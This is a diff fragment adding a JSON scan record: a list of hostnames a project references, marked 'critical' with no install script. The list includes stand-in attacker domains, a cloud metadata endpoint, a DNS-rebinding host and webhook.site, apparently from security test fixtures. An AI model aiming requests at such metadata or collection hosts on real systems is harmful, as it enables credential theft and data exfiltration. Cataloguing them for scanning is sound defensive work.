+    "cwe.mitre.org",
+    "elsewhere.test",
+    "evil.com",
+    "evil.example",
+    "example.com",
+    "example.com.evil.com",
+    "files.kitten.example",
+    "foo.test",
+    "from-env.example.com",
+    "from-env.test",
+    "from-file.test",
+    "from-flag.test",
+    "genai.owasp.org",
+    "github.com",
+    "hooks.example.com",
+    "idp.test",
+    "json-schema.org",
+    "json.schemastore.org",
+    "legacy.test",
+    "m.example",
+    "mcp.test",
+    "meta.example",
+    "metadata.google.internal",
+    "mixed.example",
+    "modelcontextprotocol.io",
+    "named.lan",
+    "nowhere.example",
+    "ok.example",
+    "opensource.org",
+    "other.local",
+    "other.test",
+    "owasp.org",
+    "p.example",
+    "placeholder.invalid",
+    "portswigger.net",
+    "prod.example.com",
+    "raw.githubusercontent.com",
+    "rebind.example",
+    "s.test",
+    "schema.getpostman.com",
+    "scripts.sil.org",
+    "slow.example",
+    "specs.example.com",
+    "staging.example",
+    "staging.example.com",
+    "staging.kitten.example",
+    "sub.example.org",
+    "target.test",
+    "tools.example",
+    "tools.internal",
+    "trusted.example.com",
+    "trusted.invalid",
+    "unreachable.example.com",
+    "webhook.site",
+    "www.w3.org",
+    "x.corp.example",
+    "x.example",
+    "x.test"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
